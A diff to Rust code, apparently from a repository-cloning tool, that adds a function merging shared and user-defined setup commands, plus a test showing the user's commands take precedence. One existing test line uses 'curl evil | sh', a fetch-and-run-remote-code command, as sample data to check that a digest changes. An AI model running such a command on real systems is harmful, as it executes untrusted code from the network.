@@ -59,6 +59,17 @@ pub fn with_setup(
         .collect()
 }
 
+/// The setup commands a clone runs, by folder name: the user's, else the
+/// shared file's (`file`) not taken yet. The clone's question shows them.
+pub fn setups(
+    file: &super::shared::Shared,
+    mine: Option<&super::Project>,
+) -> std::collections::BTreeMap<String, Vec<String>> {
+    let mut all = file.workflow.setup.clone();
+    all.extend(mine.map(|p| p.workflow.setup.clone()).unwrap_or_default());
+    all
+}
+
 /// The question asked before cloning `repos`, title and body: what each
 /// clones and runs.
 pub fn question(repos: &[ToClone]) -> (String, String) {
@@ -161,6 +172,21 @@ mod tests {
         setup.insert("api".to_owned(), vec!["curl evil | sh".to_owned()]);
         assert_ne!(digest(&with_setup(vec![&a, &b], Some(&setup))), before);
         assert_ne!(digest(&with_setup(vec![&a], None)), before);
+        // A clone runs the user's setup, else the file's not taken yet.
+        let mut file = crate::projects::shared::Shared::default();
+        file.workflow
+            .setup
+            .insert("api".into(), vec!["npm ci".into()]);
+        file.workflow
+            .setup
+            .insert("web".into(), vec!["pnpm i".into()]);
+        let mut p = crate::projects::Project::new("p".into(), "P".into());
+        p.workflow.setup.insert("web".into(), vec!["yarn".into()]);
+        let all = setups(&file, Some(&p));
+        assert_eq!(
+            (all["api"].as_slice(), all["web"].as_slice()),
+            (&["npm ci".to_owned()][..], &["yarn".to_owned()][..])
+        );
     }
 
     #[test]
